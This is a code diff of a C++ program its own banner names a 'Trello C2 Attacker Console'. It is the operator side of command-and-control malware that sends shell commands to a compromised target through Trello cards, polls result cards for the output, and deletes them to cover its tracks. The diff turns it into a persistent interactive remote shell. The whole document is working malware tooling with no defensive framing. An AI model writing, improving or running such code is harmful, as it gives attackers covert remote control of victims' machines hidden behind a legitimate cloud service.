@@ -109,97 +109,57 @@ bool FetchSingleResult(std::string& command, std::string& output) {
 
 // Original FetchResults can be kept for the manual 'results' command
 void FetchAllResults() {
-    std::string listPath = "/1/lists/" + RESULTS_LIST_ID + "/cards?filter=open";
-    std::wstring wListPath = BuildPath(listPath);
-    std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
-    if (cardsJson.empty()) {
-        std::cout << "No results or network error.\n";
-        return;
-    }
-    std::vector<std::string> cardIds   = JsonExtractArrayStrings(cardsJson, "id");
-    std::vector<std::string> cardNames = JsonExtractArrayStrings(cardsJson, "name");
-    std::vector<std::string> cardDescs = JsonExtractArrayStrings(cardsJson, "desc");
-
-    for (size_t i = 0; i < cardIds.size(); ++i) {
-        // Unescape the JSON‑escaped strings
-        std::string command = UnescapeJson(cardNames[i]);
-        std::string output  = UnescapeJson(cardDescs[i]);
-
-        std::cout << "\n===== Result =====\n";
-        std::cout << "Command: " << command << "\n";
-        std::cout << output << "\n";   // now prints real newlines
-
-        // Delete the result card after reading
-        std::string deletePath = "/1/cards/" + cardIds[i];
-        std::wstring wDeletePath = BuildPath(deletePath);
-        HttpDelete(L"api.trello.com", wDeletePath.c_str());
-    }
-    if (cardIds.empty()) {
-        std::cout << "No new results.\n";
+    std::string cmd, out;
+    while (FetchSingleResult(cmd, out)) {
+        std::cout << out;
+        if (!out.empty() && out.back() != '\n')
+            std::cout << std::endl;
     }
 }
 
 int main() {
-    std::cout << "Trello C2 Attacker Console (Interactive mode enabled)\n";
-    std::cout << "Commands:\n"
-              << "  cmd <command>    - one-shot (outside session)\n"
-              << "  interact         - start an interactive terminal session\n"
-              << "  results          - fetch all results (for one-shot)\n"
-              << "  quit             - exit\n\n";
+    std::cout << "Trello C2 Attacker Console - Persistent Interactive Mode\n";
+    std::cout << "Type commands to send to the target. Type 'results' to fetch all results, or 'exit' to quit.\n";
+    std::cout << "Starting session...\n";
 
-    std::string input;
+    // Tell the target to open a persistent shell
+    PostCommand("!session_start");
+    std::this_thread::sleep_for(std::chrono::seconds(10));
+
+    std::cout << "[*] Interactive shell ready. Type 'exit' to quit.\n";
+    std::string userCmd;
     while (true) {
-        std::cout << ">> ";
-        std::getline(std::cin, input);
-        if (input == "quit") break;
+        std::cout << "shell> ";
+        std::getline(std::cin, userCmd);
+        if (userCmd == "exit") break;
 
-        if (input.rfind("cmd ", 0) == 0) {
-            std::string command = input.substr(4);
-            PostCommand(command);
-        }
-        else if (input == "results") {
+        if (userCmd == "results") {
             FetchAllResults();
+            continue;
         }
-        else if (input == "interact") {
-            std::cout << "[*] Starting interactive session...\n";
-            PostCommand("!session_start");
-            std::this_thread::sleep_for(std::chrono::seconds(10));
 
-            // Delete any pending results (including the session start feedback)
-            FetchAllResults();
+        PostCommand(userCmd);
 
-            std::string userCmd;
-            std::cout << "[*] Interactive shell. Type 'exit' to quit.\n";
-            while (true) {
-                std::cout << "shell> ";
-                std::getline(std::cin, userCmd);
-                if (userCmd == "exit") break;
-
-                PostCommand(userCmd);
-
-                std::string cmd, out;
-                bool gotResult = false;
-                for (int attempt = 0; attempt < 30 && !gotResult; ++attempt) {
-                    if (FetchSingleResult(cmd, out)) {
-                        std::cout << out;
-                        if (!out.empty() && out.back() != '\n') std::cout << std::endl;
-                        gotResult = true;
-                    } else {
-                        std::this_thread::sleep_for(std::chrono::seconds(1));
-                    }
-                }
-                if (!gotResult)
-                    std::cout << "[!] No response within 30 seconds.\n";
+        // Wait for exactly one result card
+        std::string cmd, out;
+        bool gotResult = false;
+        for (int attempt = 0; attempt < 30 && !gotResult; ++attempt) {
+            if (FetchSingleResult(cmd, out)) {
+                std::cout << out;
+                if (!out.empty() && out.back() != '\n')
+                    std::cout << std::endl;
+                gotResult = true;
+            } else {
+                std::this_thread::sleep_for(std::chrono::seconds(1));
             }
-
-            std::cout << "[*] Stopping session...\n";
-            PostCommand("!session_stop");
-            std::this_thread::sleep_for(std::chrono::seconds(3));
-            FetchAllResults();   // optional clean‑up
         }
-        else {
-            std::cout << "Unknown command.\n";
-        }
+        if (!gotResult)
+            std::cout << "[!] No response within 30 seconds.\n";
     }
+
+    // Gracefully close the session
+    std::cout << "[*] Stopping session...\n";
+    PostCommand("!session_stop");
+    std::this_thread::sleep_for(std::chrono::seconds(3));
     return 0;
 }
